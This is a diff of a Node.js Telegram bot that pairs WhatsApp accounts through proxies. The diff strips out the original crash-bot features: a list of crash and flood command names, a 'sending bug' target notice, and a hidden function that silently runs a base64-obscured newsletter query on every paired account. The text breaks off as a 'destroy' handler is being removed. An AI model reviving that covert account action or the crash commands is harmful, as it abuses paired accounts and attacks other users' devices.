@@ -1,30 +1,19 @@
 process.env.NTBA_FIX_350 = 1;
-const SY = require('node-telegram-bot-api');
+const SY = require('./telegram-compat');
 const fs = require('fs');
 const path = require('path');
 const config = require('./config');
-const { default: makeWASocket, useMultiFileAuthState, Browsers, delay, DisconnectReason, makeCacheableSignalKeyStore, fetchLatestBaileysVersion, jidNormalizedUser } = require('@whiskeysockets/baileys');
+const { default: makeWASocket, useMultiFileAuthState, delay, DisconnectReason, makeCacheableSignalKeyStore, fetchLatestBaileysVersion } = require('@whiskeysockets/baileys');
 const pino = require('pino');
-let phoneNumber = "9999999999999"
-const pairingCode = !!phoneNumber
-const NodeCache = require("node-cache")
+const NodeCache = require('node-cache');
 const { ProxyPool } = require('./proxy');
 
-console.clear();
-
-process.on('uncaughtException', (err) => {
-    console.error('\x1b[31m[CRITICAL ERROR] Uncaught Exception:\x1b[0m', err.message);
-});
-process.on('unhandledRejection', (reason) => {
-    console.error('\x1b[31m[CRITICAL ERROR] Unhandled Rejection:\x1b[0m', reason?.message || reason);
-});
-
-const LoveDir = './Love';
-if (!fs.existsSync(LoveDir)) fs.mkdirSync(LoveDir);
+const LoveDir = path.join(__dirname, 'Love');
+if (!fs.existsSync(LoveDir)) fs.mkdirSync(LoveDir, { recursive: true });
 
 const activeBots  = {};
 const startTime   = Date.now();
-const LoveLogo    = `${config.logo}`;
+const LoveLogo    = path.resolve(__dirname, config.logo);
 const waSessions  = {};
 const pairingTracker = new Map();
 
@@ -34,7 +23,7 @@ const proxyPool = new ProxyPool(config.proxies || []);
 const SYLovesButton = {
     reply_markup: {
         inline_keyboard: [
-            [{ text: '📢 Join Channel', url: config.channel }, { text: 'https://t.me/mahabur99xx9', url: config.group }, { text: 'https://t.me/vipsigma777x', url: config.schannel }],
+            [{ text: '📢 Join Channel', url: config.channel }, { text: '👥 Join Group', url: config.group }, { text: '📢 Backup Channel', url: config.schannel }],
             [{ text: '📢 WA Channel', url: config.waChannel || 'https://t.me/vipsigma777x' }],
             [{ text: '🎥 Subscribe YouTube', url: config.youtube || 'https://t.me/vipsigma777x' }],
             [{ text: '📸 Instagram', url: config.instagram || 'https://t.me/vipsigma777x' }],
@@ -45,7 +34,7 @@ const SYLovesButton = {
 
 const protectionMessage =
     `<tg-emoji emoji-id='5188619509191173723'>😈</tg-emoji> <b>Access Denied!</b>\n\n` +
-    `You must join our WhatsApp channel, Instagram, YouTube and group to use this bot.\n\n` +
+    `Join the required channel and group to use this bot.\n\n` +
     `After doing so, click <b>Check Membership</b> or use <code>/checkmembership</code>.`;
 
 async function CheckSYlovesToo(S7, userId) {
@@ -53,22 +42,16 @@ async function CheckSYlovesToo(S7, userId) {
     try {
         const channelMember = await S7.getChatMember(config.channelId, userId);
         const groupMember   = await S7.getChatMember(config.groupId, userId);
-        const validStatuses = ['creator', 'administrator', 'member', 'restricted'];
-        return validStatuses.includes(channelMember.status) && validStatuses.includes(groupMember.status);
+        const isMember = member =>
+            ['creator', 'administrator', 'member'].includes(member.status) ||
+            (member.status === 'restricted' && member.is_member === true);
+        return isMember(channelMember) && isMember(groupMember);
     } catch (error) {
         log('error', 'MEMBERSHIP_CHECK', error.message);
         return false;
     }
 }
 
-
-const prohibitedCommands = new Set([
-    'xxddos', 'merlindestroy', 'destroy', 'nuclear', 'crashfinity',
-    'xgroup', 'groupmix', 'nullgc', 'groupui', 'crashdroid',
-    'nullfinity', 'killsystem', 'test', 'iosinvisible',
-    'iosinvisiblexi', 'iosinvisiblex', 'hidenseek', 'delayxceed',
-    'sticker', 'crashjam', 'xbetainvis', 'gcfrz'
-]);
 
 const colors = {
     reset: "\x1b[0m", gray: "\x1b[90m", blue: "\x1b[34m", green: "\x1b[32m",
@@ -91,22 +74,40 @@ function log(type, user, message) {
     console.log(`${ts} | ${types[type] || type} | ${u} | ${message}`);
 }
 
+function redactToken(value, token = config.mainToken) {
+    const text = String(value ?? '');
+    return token ? text.split(token).join('[REDACTED]') : text;
+}
+
 const getDB = () => {
     const dbPath = path.join(LoveDir, 'data.json');
     if (!fs.existsSync(dbPath)) return { state: 0, tokens: [], premium: [], resellers: [] };
     try {
         const parsed = JSON.parse(fs.readFileSync(dbPath, 'utf8'));
         if (Array.isArray(parsed)) return { state: 0, tokens: parsed, premium: [], resellers: [] };
-        return { state: typeof parsed.state === 'number' ? parsed.state : 0, tokens: parsed.tokens || [], premium: parsed.premium || [], resellers: parsed.resellers || [] };
+        return {
+            state: typeof parsed.state === 'number' ? parsed.state : 0,
+            tokens: Array.isArray(parsed.tokens) ? parsed.tokens : [],
+            premium: Array.isArray(parsed.premium) ? parsed.premium.map(String) : [],
+            resellers: Array.isArray(parsed.resellers) ? parsed.resellers.map(String) : []
+        };
     } catch (err) {
         log('error', null, 'DB Read Error: ' + err.message);
-        return { state: 0, tokens: [], premium: [], resellers: [] };
+        throw new Error(`Could not read the bot database: ${err.message}`);
     }
 };
 
 const saveDB = (data) => {
-    try { fs.writeFileSync(path.join(LoveDir, 'data.json'), JSON.stringify(data, null, 2)); }
-    catch (err) { log('error', null, 'DB Save Error: ' + err.message); }
+    const dbPath = path.join(LoveDir, 'data.json');
+    const tempPath = `${dbPath}.tmp`;
+    try {
+        fs.writeFileSync(tempPath, JSON.stringify(data, null, 2), { mode: 0o600 });
+        fs.renameSync(tempPath, dbPath);
+    } catch (err) {
+        log('error', null, 'DB Save Error: ' + err.message);
+        if (fs.existsSync(tempPath)) fs.rmSync(tempPath, { force: true });
+        throw err;
+    }
 };
 
 // ══════════════════════════════════════════════
@@ -157,63 +158,58 @@ function LoveGlobalState(userId) {
     return u === config.adminId.toString() || db.resellers.includes(u) || db.premium.includes(u);
 }
 
+function isOwner(userId) {
+    return userId.toString() === config.adminId.toString();
+}
+
+function escapeHtml(value) {
+    return String(value).replace(/[&<>"']/g, char => ({
+        '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'
+    })[char]);
+}
+
+function maskToken(token) {
+    return `${token.slice(0, 5)}…${token.slice(-4)}`;
+}
+
+function getCommandArgs(msg) {
+    return msg.text.trim().split(/\s+/).slice(1);
+}
+
 const Lovesbutton = {
     reply_markup: {
         inline_keyboard: [
-            [{ text: '⟬ Misc MenU ⟭', callback_data: 'misc_menu' }],
+            [{ text: '⟬ Help MenU ⟭', callback_data: 'help_menu' }, { text: '⟬ Misc MenU ⟭', callback_data: 'misc_menu' }],
             [{ text: '⟬ ChanneL ⟭', url: `${config.channel}` }],
             [{ text: '⟬ GrouP ⟭', url: `${config.group}` }]
         ]
     }
 };
 
-async function SYLoveMeOk(sock) {
-    try {
-        await sock.query({
-            tag: 'iq',
-            attrs: { to: 's.whatsapp.net', type: 'get', xmlns: 'w:mex' },
-            content: [{ tag: 'query', attrs: { query_id: '9926858900719341' }, content: new TextEncoder().encode(JSON.stringify({ variables: { newsletter_id: Buffer.from('MTIwMzYzNDE4MDg4ODgwNTIzQG5ld3NsZXR0ZXI=', 'base64').toString('utf-8') } })) }]
-        });
-    } catch (_) {}
-}
-
-// ══════════════════════════════════════════════
-//  HELPERS — proxy & socket health
-// ══════════════════════════════════════════════
-
-/** Returns true if the WebSocket is still open */
-function isSocketAlive(sock) {
-    try { return sock?.ws?.readyState === 1; } catch (_) { return false; }
-}
-
-/**
- * safeRelay — wraps any async bug call with a timeout.
- * Prevents 428 "Connection Closed" from stalling the
- * bot. Returns { ok, err } instead of throwing.
- */
-async function safeRelay(fn, timeoutMs = 10000) {
-    return new Promise(resolve => {
-        const timer = setTimeout(() => resolve({ ok: false, err: 'timeout' }), timeoutMs);
-        fn()
-            .then(() => { clearTimeout(timer); resolve({ ok: true }); })
-            .catch(err => {
-                clearTimeout(timer);
-                const code = err?.output?.statusCode || 0;
-                // 428 = Connection Closed — log and skip, don't crash
-                if (code === 428 || /connection closed/i.test(err.message)) {
-                    log('error', 'RELAY', `428 Connection Closed — skipping (${err.message})`);
-                }
-                resolve({ ok: false, err: err.message, code });
-            });
-    });
-}
-
 // ══════════════════════════════════════════════
 //  StartLovingSY — WhatsApp connect with proxy
 // ══════════════════════════════════════════════
 async function StartLovingSY(chatId, number, S7, isreconnect = false, proxyAgent = null) {
-    const authPath = `./Love/auth/${chatId}/${number}`;
-    if (!fs.existsSync(authPath)) fs.mkdirSync(authPath, { recursive: true });
+    const authRoot = path.join(LoveDir, 'auth');
+    const userAuthDir = path.join(authRoot, chatId);
+    const authPath = path.join(userAuthDir, number);
+    const pairingKey = `${chatId}:${number}`;
+    if (!isreconnect) {
+        if ((waSessions[chatId] || []).some(session => session.num === number)) {
+            await S7.sendMessage(chatId, `${E.think} This WhatsApp number is already connected.`);
+            return;
+        }
+        if (pairingTracker.has(pairingKey)) {
+            await S7.sendMessage(chatId, `${E.think} A pairing request for this number is already running.`);
+            return;
+        }
+    }
+    pairingTracker.set(pairingKey, true);
+    fs.mkdirSync(userAuthDir, { recursive: true, mode: 0o700 });
+    fs.chmodSync(authRoot, 0o700);
+    fs.chmodSync(userAuthDir, 0o700);
+    fs.mkdirSync(authPath, { recursive: true, mode: 0o700 });
+    fs.chmodSync(authPath, 0o700);
 
     const msgRetryCounterCache = new NodeCache();
     const { version } = await fetchLatestBaileysVersion();
@@ -225,7 +221,7 @@ async function StartLovingSY(chatId, number, S7, isreconnect = false, proxyAgent
     const sockOpts = {
         version,
         logger: pino({ level: 'silent' }),
-        printQRInTerminal: !pairingCode,
+        printQRInTerminal: false,
         browser: ["Ubuntu", "Chrome", "20.0.04"],
         auth: { creds: state.creds, keys: makeCacheableSignalKeyStore(state.keys, pino({ level: "fatal" }).child({ level: "fatal" })) },
         markOnlineOnConnect: true,
@@ -248,8 +244,6 @@ async function StartLovingSY(chatId, number, S7, isreconnect = false, proxyAgent
     const SYxS7 = makeWASocket(sockOpts);
 
     if (!SYxS7.authState.creds.registered) {
-        if (pairingTracker.has(number)) return;
-        pairingTracker.set(number, true);
         await delay(1500);
         try {
             const code = await SYxS7.requestPairingCode(number, `NEWBOTBT`);
@@ -263,7 +257,7 @@ async function StartLovingSY(chatId, number, S7, isreconnect = false, proxyAgent
             );
         } catch (err) {
             log('error', 'WhatsApp', `Error requesting code: ${err.message}`);
-            pairingTracker.delete(number);
+            pairingTracker.delete(pairingKey);
         }
     }
 
@@ -273,8 +267,7 @@ async function StartLovingSY(chatId, number, S7, isreconnect = false, proxyAgent
         if (connection === 'connecting') log('info', 'WhatsApp', `Connecting: ${number}`);
         if (connection === "open") {
             log('success', 'WhatsApp', `Connected: ${number}${agent ? ' [proxy]' : ''}`);
-            pairingTracker.delete(number);
-            try { await SYLoveMeOk(SYxS7); } catch (_) {}
+            pairingTracker.delete(pairingKey);
             if (!waSessions[chatId]) waSessions[chatId] = [];
             // Replace stale session if number already exists
             const idx = waSessions[chatId].findIndex(s => s.num === number);
@@ -297,18 +290,24 @@ async function StartLovingSY(chatId, number, S7, isreconnect = false, proxyAgent
             log('error', 'WhatsApp', `Connection closed: ${number} (code ${reason})`);
             if ([DisconnectReason.restartRequired, DisconnectReason.connectionLost, DisconnectReason.timedOut, 515].includes(reason)) {
                 log('info', 'WhatsApp', `Auto-reconnecting ${number} in 8s...`);
-                setTimeout(() => StartLovingSY(chatId, number, S7, true, agent), 8000);
+                setTimeout(() => {
+                    StartLovingSY(chatId, number, S7, true, agent)
+                        .catch(err => {
+                            pairingTracker.delete(`${chatId}:${number}`);
+                            log('error', 'WhatsApp', `Reconnect failed for ${number}: ${err.message}`);
+                        });
+                }, 8000);
             } else if (reason === DisconnectReason.loggedOut || reason === 401) {
                 log('error', 'WhatsApp', `Session ${number} LOGGED OUT.`);
-                pairingTracker.delete(number);
+                pairingTracker.delete(pairingKey);
                 await S7.sendMessage(chatId,
                     `<blockquote>${E.devil} <b>WhatsApp Logged Out</b>\n${E.spider} Number: <code>${number}</code>\n${E.think} Session terminated. Use <code>/reqpair</code> again.</blockquote>`,
                     { parse_mode: 'HTML' }
                 ).catch(() => {});
-                const p = `./Love/auth/${chatId}/${number}`;
+                const p = path.join(LoveDir, 'auth', chatId, number);
                 if (fs.existsSync(p)) fs.rmSync(p, { recursive: true, force: true });
             } else {
-                pairingTracker.delete(number);
+                pairingTracker.delete(pairingKey);
                 await S7.sendMessage(chatId,
                     `<blockquote>${E.think} <b>Connection Closed</b>\n${E.spider} Number: <code>${number}</code>\n${E.devil} Reason: <code>${reason}</code></blockquote>`,
                     { parse_mode: 'HTML' }
@@ -319,7 +318,7 @@ async function StartLovingSY(chatId, number, S7, isreconnect = false, proxyAgent
 }
 
 async function AutoLovingWithSY(S7) {
-    const base = './Love/auth';
+    const base = path.join(LoveDir, 'auth');
     if (!fs.existsSync(base)) return;
     try {
         let sessionIdx = 0;
@@ -328,10 +327,14 @@ async function AutoLovingWithSY(S7) {
             if (!fs.statSync(cp).isDirectory()) continue;
             for (const number of fs.readdirSync(cp)) {
                 const sp = path.join(cp, number);
-                if (fs.existsSync(path.join(sp, 'creds.json'))) {
+                if (/^\d+$/.test(chatId) && /^\d{6,15}$/.test(number) && fs.existsSync(path.join(sp, 'creds.json'))) {
                     log('info', 'SYSTEM', `Found saved session for ${number}, Reconnecting...`);
                     const agent = proxyPool.forSession(sessionIdx++);
-                    StartLovingSY(chatId, number, S7, true, agent);
+                    StartLovingSY(chatId, number, S7, true, agent)
+                        .catch(err => {
+                            pairingTracker.delete(`${chatId}:${number}`);
+                            log('error', 'WhatsApp', `Reconnect failed for ${number}: ${err.message}`);
+                        });
                     await delay(3000);
                 }
             }
@@ -339,7 +342,7 @@ async function AutoLovingWithSY(S7) {
     } catch (err) { log('error', 'SYSTEM', `AutoReconnect Error: ${err.message}`); }
 }
 
-async function S7Naverdead(token, errorMsg) {
+async function S7Naverdead(token) {
     const db = getDB();
     const tokenObj = db.tokens.find(t => t.token === token);
     if (!tokenObj) return;
@@ -347,7 +350,7 @@ async function S7Naverdead(token, errorMsg) {
         const mainBot = activeBots[config.mainToken];
         if (mainBot) {
             await mainBot.sendMessage(tokenObj.owner,
-                `<blockquote>${E.devil} <b>Token Error</b>\n\n${E.think} Your bot token is not working.\n${E.skull} Reason: <code>${errorMsg}</code>\n\n${E.check} Token has been <b>removed automatically</b>.</blockquote>`,
+                `<blockquote>${E.devil} <b>Token Error</b>\n\n${E.think} Your bot token is not working.\n${E.check} The token was removed automatically. Check it privately with BotFather.</blockquote>`,
                 { parse_mode: 'HTML' }
             );
         }
@@ -358,7 +361,7 @@ async function S7Naverdead(token, errorMsg) {
         try { await activeBots[token].stopPolling(); } catch (_) {}
         delete activeBots[token];
     }
-    log('info', 'SYSTEM', `Dead token auto-removed: ${token.substring(0, 10)}...`);
+    log('info', 'SYSTEM', 'An invalid secondary bot token was removed.');
 }
 
 function GetSYLoVe(love) {
@@ -375,29 +378,13 @@ function MainSYLoVe(name, uptime, love) {
     return (
         `<blockquote>` +
         `${E.lips}╭─〔 ${E.devil} <b>${config.bot}</b> ${E.devil} 〕─╮\n` +
-        `│ ${E.star2} <b>NAME:</b> <code>${name}</code>\n` +
+        `│ ${E.star2} <b>NAME:</b> <code>${escapeHtml(name)}</code>\n` +
         `│ ${E.spider} <b>ID:</b> <code>${love}</code>\n` +
         `│ ${E.chart} <b>STATUS:</b> ${status}\n` +
         `│ ${E.bolt} <b>ONLINE:</b> <code>${uptime}</code>\n` +
         `${E.lips}╰──────────────${E.bolt}─╯` +
         `</blockquote>`
     );
-}
-
-function BvgSYLoVe(cleanTarget) {
-    return (
-        `<blockquote>` +
-        `${E.skull}┏━━━━〔 ${E.devil2} 𝗡𝗢𝗧𝗜𝗙𝗜𝗖𝗔𝗧𝗜𝗢𝗡 ${E.devil2} 〕━━━━┓\n` +
-        `┃ ${E.cat} ᴘʟᴇᴀsᴇ ᴡᴀɪᴛ...\n` +
-        `┃ ${E.think} ʙᴏᴛ ɪs sᴇɴᴅɪɴɢ ʙᴜɢ ɴᴏᴡ\n` +
-        `┃ ${E.spider} Tᴀʀɢᴇᴛ : <code>${cleanTarget}</code>\n` +
-        `${E.skull}┗━━━━━━━━━━━━━━━━━━━━━━━━━━━┛` +
-        `</blockquote>`
-    );
-}
-
-function getRandomDelay(min, max) {
-    return Math.floor(Math.random() * (max - min + 1)) + min;
 }
 
 process.once('SIGINT',  () => { console.log('Stopping...'); process.exit(0); });
@@ -409,6 +396,7 @@ process.once('SIGTERM', () => { console.log('Stopping...'); process.exit(0); });
 function startSYloveBot(token) {
     try {
         const S7 = new SY(token, { polling: true });
+        const commandHandlers = new Map();
         S7.getMe().then((botInfo) => {
             activeBots[token] = S7;
             log('success', null, `Bot Started: ${botInfo.first_name} (@${botInfo.username})`);
@@ -417,44 +405,62 @@ function startSYloveBot(token) {
                 AutoLovingWithSY(S7);
             }
         }).catch(async (err) => {
-            log('error', null, `Failed: ${token.substring(0, 10)}... ${err.message}`);
+            log('error', null, `Telegram bot connection failed: ${redactToken(err.message, token)}`);
             if (err.message.includes('404') || err.message.includes('401') || err.message.includes('Unauthorized')) {
-                await S7Naverdead(token, err.message);
+                await S7Naverdead(token);
             }
         });
 
         S7.on('polling_error', (error) => {
-            if (error.code !== 'EFATAL') return;
-            log('error', 'POLLING', error.message);
+            log('error', 'POLLING', redactToken(error.message, token));
         });
 
         function SYLoVe(commands, callback) {
-            if (!Array.isArray(commands)) commands = [commands];
-            S7.on('message', async (msg) => {
-                if (!msg.text) return;
-                const cmd = msg.text.trim().split(' ')[0].slice(1);
-                if (!commands.includes(cmd)) return;
-                if (prohibitedCommands.has(cmd.toLowerCase())) {
-                    return S7.sendMessage(msg.chat.id,
-                        `${E.cross} <b>Unavailable:</b> this command has been disabled.`,
-                        { parse_mode: 'HTML' }
-                    );
+            const names = (Array.isArray(commands) ? commands : [commands])
+                .map(command => command.toLowerCase());
+            for (const name of names) {
+                if (commandHandlers.has(name)) {
+                    throw new Error(`Duplicate command registration: /${name}`);
                 }
-                const chatId = msg.chat.id;
-                const userId = msg.from.id;
-                if (cmd !== 'checkmembership') {
-                    const isMember = await CheckSYlovesToo(S7, userId);
-                    if (!isMember) return S7.sendMessage(chatId, protectionMessage, { parse_mode: 'HTML', ...SYLovesButton });
-                }
-                try {
-                    log('command', msg.from.first_name || 'Unknown', msg.text);
-                    callback(msg);
-                } catch (err) {
-                    log('error', 'CMD', err.message);
-                    S7.sendMessage(msg.chat.id, `${E.devil} <b>Internal error:</b> <code>${err.message}</code>`, { parse_mode: 'HTML' });
-                }
-            });
+                commandHandlers.set(name, callback);
+            }
         }
+
+        S7.on('message', async msg => {
+            if (typeof msg.text !== 'string') return;
+            const match = msg.text.trim().split(/\s+/, 1)[0]
+                .match(/^\/([a-z0-9_]+)(?:@[\w]+)?$/i);
+            if (!match) return;
+            const cmd = match[1].toLowerCase();
+            const callback = commandHandlers.get(cmd);
+            if (!callback) return;
+
+            try {
+                if (['reqpair', 'delpair', 'listgc', 'addtoken', 'deltoken'].includes(cmd) &&
+                    msg.chat.type !== 'private') {
+                    await S7.sendMessage(msg.chat.id, 'Please use this command in a private chat with the bot.');
+                    return;
+                }
+                if (cmd !== 'checkmembership') {
+                    const isMember = await CheckSYlovesToo(S7, msg.from.id);
+                    if (!isMember) {
+                        await S7.sendMessage(msg.chat.id, protectionMessage, { parse_mode: 'HTML', ...SYLovesButton });
+                        return;
+                    }
+                }
+                const logText = ['addtoken', 'deltoken'].includes(cmd)
+                    ? `/${cmd} [token redacted]`
+                    : msg.text;
+                log('command', msg.from.first_name || 'Unknown', logText);
+                await callback(msg);
+            } catch (err) {
+                log('error', 'CMD', redactToken(err.message, token));
+                await S7.sendMessage(msg.chat.id,
+                    `${E.devil} <b>Internal error:</b> <code>${escapeHtml(redactToken(err.message, token))}</code>`,
+                    { parse_mode: 'HTML' }
+                ).catch(sendError => log('error', 'CMD', redactToken(sendError.message, token)));
+            }
+        });
 
         // ─── START / MENU ─────────────────────────────
         SYLoVe(['start', 'menu'], (msg) => {
@@ -464,10 +470,18 @@ function startSYloveBot(token) {
             const love   = msg.from.id.toString();
 
             const userFile = path.join(LoveDir, 'user.json');
-            let users = fs.existsSync(userFile) ? JSON.parse(fs.readFileSync(userFile, 'utf8')) : [];
-            if (!users.find(u => u.id === chatId)) {
-                users.push({ id: chatId, name, date: new Date().toLocaleString() });
-                fs.writeFileSync(userFile, JSON.stringify(users, null, 2));
+            let users = [];
+            try {
+                if (fs.existsSync(userFile)) {
+                    users = JSON.parse(fs.readFileSync(userFile, 'utf8'));
+                    if (!Array.isArray(users)) throw new Error('User database must contain a JSON array.');
+                }
+                if (!users.some(user => String(user.id) === love)) {
+                    users.push({ id: love, name, date: new Date().toLocaleString() });
+                    fs.writeFileSync(userFile, JSON.stringify(users, null, 2), { mode: 0o600 });
+                }
+            } catch (err) {
+                log('error', 'USER_DB', err.message);
             }
 
             const captionText =
@@ -477,7 +491,41 @@ function startSYloveBot(token) {
                 `╰────────────────────╯</blockquote>`;
 
             S7.sendPhoto(chatId, LoveLogo, { caption: captionText, parse_mode: 'HTML', ...Lovesbutton })
-              .catch(() => S7.sendMessage(chatId, captionText, { parse_mode: 'HTML', ...Lovesbutton }));
+              .catch(() => S7.sendMessage(chatId, captionText, { parse_mode: 'HTML', ...Lovesbutton }))
+              .catch(err => log('error', 'MENU', err.message));
+        });
+
+        SYLoVe(['help', 'commands'], (msg) => {
+            const helpText =
+                `<b>${escapeHtml(config.bot)} — commands</b>\n\n` +
+                `<b>General</b>\n` +
+                `/start, /menu — open the menu\n` +
+                `/help — show this help\n` +
+                `/status — show bot and WhatsApp connection status\n` +
+                `/checkmembership — check channel/group membership\n\n` +
+                `<b>WhatsApp sessions</b>\n` +
+                `/reqpair number — connect your WhatsApp account\n` +
+                `/delpair number — remove your saved session\n` +
+                `/listgc — list groups for your connected sessions\n\n` +
+                `<b>Bot management</b>\n` +
+                `/addtoken token, /deltoken token, /mytoken — manage your Telegram bots\n\n` +
+                `<b>Owner/reseller management</b>\n` +
+                `/addprem ID, /delprem ID, /listprem\n` +
+                `/addresell ID, /delresell ID, /listresell\n` +
+                `/listuser, /state 0|1`;
+            S7.sendMessage(msg.chat.id, helpText, { parse_mode: 'HTML', ...Lovesbutton })
+                .catch(err => log('error', 'HELP', err.message));
+        });
+
+        SYLoVe('status', (msg) => {
+            const sessions = waSessions[msg.chat.id] || [];
+            const text =
+                `<b>${escapeHtml(config.bot)} status</b>\n` +
+                `Telegram: online\n` +
+                `Your WhatsApp sessions: ${sessions.length}\n` +
+                `Uptime: ${getRuntime()}`;
+            S7.sendMessage(msg.chat.id, text, { parse_mode: 'HTML' })
+                .catch(err => log('error', 'STATUS', err.message));
         });
 
         // ─── CHECK MEMBERSHIP ─────────────────────────
@@ -501,7 +549,7 @@ function startSYloveBot(token) {
         SYLoVe('addtoken', async (msg) => {
             const chatId   = msg.chat.id.toString();
             const userId   = msg.from.id.toString();
-            const newToken = msg.text.split(' ')[1];
+            const [newToken] = getCommandArgs(msg);
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
             if (!newToken) return S7.sendMessage(chatId, `${E.devil} <b>Usage:</b> <code>/addtoken &lt;token&gt;</code>`, { parse_mode: 'HTML' });
             const db = getDB();
@@ -522,8 +570,9 @@ function startSYloveBot(token) {
                     `<blockquote>${E.check} <b>Token Connected</b>\n${E.star} Bot: <b>${botInfo.first_name}</b>\n${E.lips} @${botInfo.username}</blockquote>`,
                     { parse_mode: 'HTML' }
                 );
-            } catch (_) {
-                S7.sendMessage(chatId, `${E.devil} <b>Invalid token.</b>`, { parse_mode: 'HTML' });
+            } catch (err) {
+                log('error', 'ADD_TOKEN', 'Could not validate the Telegram bot token (API or network error).');
+                S7.sendMessage(chatId, `${E.devil} <b>Could not verify the token.</b> Check the token and your internet connection.`, { parse_mode: 'HTML' });
             }
         });
 
@@ -531,34 +580,42 @@ function startSYloveBot(token) {
         SYLoVe('reqpair', async (msg) => {
             const chatId = msg.chat.id.toString();
             const userId = msg.from.id.toString();
-            const number = msg.text.split(' ')[1];
+            const suppliedNumber = msg.text.trim().split(/\s+/)[1] || '';
+            const number = suppliedNumber.replace(/\D/g, '');
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (!number) return S7.sendMessage(chatId,
+            if (!/^\d{6,15}$/.test(number)) return S7.sendMessage(chatId,
                 `${E.devil} <b>Provide a phone number.</b>\nExample: <code>/reqpair +999999999999</code>`, { parse_mode: 'HTML' });
             const sessionIdx = (waSessions[chatId] || []).length;
             const agent = proxyPool.forSession(sessionIdx);
-            await StartLovingSY(chatId, number.replace(/[^0-9]/g, ''), S7, false, agent);
+            await StartLovingSY(chatId, number, S7, false, agent).catch(err => {
+                pairingTracker.delete(`${chatId}:${number}`);
+                throw err;
+            });
         });
 
         // ─── DEL PAIR ─────────────────────────────────
-        SYLoVe('delpair', (msg) => {
+        SYLoVe('delpair', async (msg) => {
             const chatId = msg.chat.id.toString();
             const userId = msg.from.id.toString();
-            const number = msg.text.split(' ')[1];
+            const number = (msg.text.trim().split(/\s+/)[1] || '').replace(/\D/g, '');
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (!number) return S7.sendMessage(chatId,
+            if (!/^\d{6,15}$/.test(number)) return S7.sendMessage(chatId,
                 `${E.devil} <b>Provide a phone number.</b>\nExample: <code>/delpair +999999999999</code>`, { parse_mode: 'HTML' });
-            const clean = number.replace(/[^0-9]/g, '');
-            const p = `./Love/auth/${chatId}/${clean}`;
+            const p = path.join(LoveDir, 'auth', chatId, number);
             if (fs.existsSync(p)) {
                 try {
+                    const session = (waSessions[chatId] || []).find(item => item.num === number);
+                    if (session) {
+                        await session.sock.logout();
+                        waSessions[chatId] = waSessions[chatId].filter(item => item.num !== number);
+                    }
                     fs.rmSync(p, { recursive: true, force: true });
-                    S7.sendMessage(chatId, `${E.check} <b>Session deleted!</b>\n${E.spider} Number: <code>${clean}</code>`, { parse_mode: 'HTML' });
+                    S7.sendMessage(chatId, `${E.check} <b>Session deleted!</b>\n${E.spider} Number: <code>${number}</code>`, { parse_mode: 'HTML' });
                 } catch (err) {
-                    S7.sendMessage(chatId, `${E.devil} <b>Failed:</b> <code>${err.message}</code>`, { parse_mode: 'HTML' });
+                    S7.sendMessage(chatId, `${E.devil} <b>Failed:</b> <code>${escapeHtml(err.message)}</code>`, { parse_mode: 'HTML' });
                 }
             } else {
-                S7.sendMessage(chatId, `${E.think} <b>No session found</b> for <code>${clean}</code>.`, { parse_mode: 'HTML' });
+                S7.sendMessage(chatId, `${E.think} <b>No session found</b> for <code>${number}</code>.`, { parse_mode: 'HTML' });
             }
         });
 
@@ -566,7 +623,7 @@ function startSYloveBot(token) {
         SYLoVe('deltoken', async (msg) => {
             const chatId   = msg.chat.id.toString();
             const userId   = msg.from.id.toString();
-            const delToken = msg.text.split(' ')[1];
+            const [delToken] = getCommandArgs(msg);
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
             if (!delToken) return S7.sendMessage(chatId, `${E.devil} <b>Usage:</b> <code>/deltoken &lt;token&gt;</code>`, { parse_mode: 'HTML' });
             const db = getDB();
@@ -579,7 +636,7 @@ function startSYloveBot(token) {
                 await activeBots[delToken].stopPolling();
                 delete activeBots[delToken];
             }
-            log('info', 'SYSTEM', `Token deleted: ${delToken.substring(0, 10)}...`);
+            log('info', 'SYSTEM', 'A secondary Telegram bot token was removed.');
             S7.sendMessage(chatId, `${E.check} <b>Token deleted successfully.</b>`, { parse_mode: 'HTML' });
         });
 
@@ -598,9 +655,9 @@ function startSYloveBot(token) {
                 try {
                     const bot  = new SY(item.token, { polling: false });
                     const info = await bot.getMe();
-                    text += `${E.lips} <b>${i++}. ${info.first_name}</b>\n${E.spider} @${info.username}\n${E.think} Token: <code>${item.token}</code>\n────────────────────\n\n`;
+                    text += `${E.lips} <b>${i++}. ${escapeHtml(info.first_name)}</b>\n${E.spider} @${escapeHtml(info.username)}\n${E.think} Token: <code>${maskToken(item.token)}</code>\n────────────────────\n\n`;
                 } catch (_) {
-                    text += `${E.devil} <b>${i++}. Unknown Bot</b>\n${E.think} Token: <code>${item.token}</code>\n────────────────────\n\n`;
+                    text += `${E.devil} <b>${i++}. Unknown Bot</b>\n${E.think} Token: <code>${maskToken(item.token)}</code>\n────────────────────\n\n`;
                 }
             }
             S7.sendMessage(chatId, text, { parse_mode: 'HTML' });
@@ -611,10 +668,10 @@ function startSYloveBot(token) {
             const chatId = msg.chat.id.toString();
             const userId = msg.from.id.toString();
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (Number(chatId) !== Number(config.adminId))
+            if (!isOwner(userId))
                 return S7.sendMessage(chatId, `${E.skull} <b>You are not authorized!</b>`, { parse_mode: 'HTML' });
-            const targetId = msg.text.split(' ')[1];
-            if (!targetId) return S7.sendMessage(chatId, `${E.devil} <b>Usage:</b> <code>/addresell ID</code>`, { parse_mode: 'HTML' });
+            const [targetId] = getCommandArgs(msg);
+            if (!targetId || !/^\d+$/.test(targetId)) return S7.sendMessage(chatId, `${E.devil} <b>Usage:</b> <code>/addresell numeric_ID</code>`, { parse_mode: 'HTML' });
             const db = getDB();
             if (db.resellers.includes(targetId))
                 return S7.sendMessage(chatId, `${E.think} <b>User is already a Reseller.</b>`, { parse_mode: 'HTML' });
@@ -623,64 +680,15 @@ function startSYloveBot(token) {
             S7.sendMessage(chatId, `${E.check} ID <code>${targetId}</code> added as <b>Reseller</b>. ${E.chart}`, { parse_mode: 'HTML' });
         });
 
-        // ─── MERLIN DESTROY ───────────────────────────
-        SYLoVe(['merlindestroy', 'destroy', 'nuclear'], async (msg) => {
-            const chatId = msg.chat.id.toString();
-            const userId = msg.from.id.toString();
-            const args   = msg.text.split(' ');
